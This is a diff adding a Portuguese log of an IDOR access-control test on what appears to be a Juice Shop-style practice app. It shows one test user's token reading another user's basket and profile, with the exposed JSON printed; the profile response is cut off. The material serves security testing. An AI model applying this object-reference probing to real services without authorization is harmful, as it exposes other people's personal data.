@@ -1,0 +1,20 @@
+Verificacao sistematica de IDOR entre usuarios - WSTG-ATHZ-04
+
+Usuario A registrado: email=tcc_idor_A_a93daf12@test.com id=39 basket_id=19
+Usuario B registrado: email=tcc_idor_B_21f4c8cb@test.com id=40 basket_id=20
+
+--- Ponto de verificacao 1: GET /rest/basket/:id (carrinho de B, usando token de A) ---
+  status=200 -> FALHA: acesso NAO negado (IDOR confirmado)
+  corpo da resposta (dados de B expostos para A): {"status":"success","data":{"id":20,"coupon":null,"UserId":40,"createdAt":"2026-11-18T20:25:16.267Z","updatedAt":"2026-11-18T20:25:16.267Z","Products":[]}}
+
+--- Ponto de verificacao 2: GET /api/Users/:id (perfil de B, usando token de A) ---
+  status=200 -> FALHA: acesso NAO negado (IDOR confirmado)
+  corpo da resposta (dados de B expostos para A): {"status":"success","data":{"id":40,"username":"","email":"tcc_idor_B_21f4c8cb@test.com","role":"customer","deluxeToken":"","lastLoginIp":"0.0.0.0","profileImage":"/assets/public/images/uploads/default.svg","isActive":true,"createdAt":"2026-11-18T20:25:16.231Z","updatedAt":"2026-11-18T20:25:16.231Z"
+
+======================================================================
+RELATORIO FINAL (cobertura sistematica WSTG-ATHZ-04)
+======================================================================
+1) /rest/basket/:id (carrinho de outro usuario): VULNERAVEL (IDOR)
+2) /api/Users/:id (perfil de outro usuario):     VULNERAVEL (IDOR)
+
+Cobertura testada: 2 usuarios de teste (A, B), 2 endpoints distintos referenciando objeto por id.
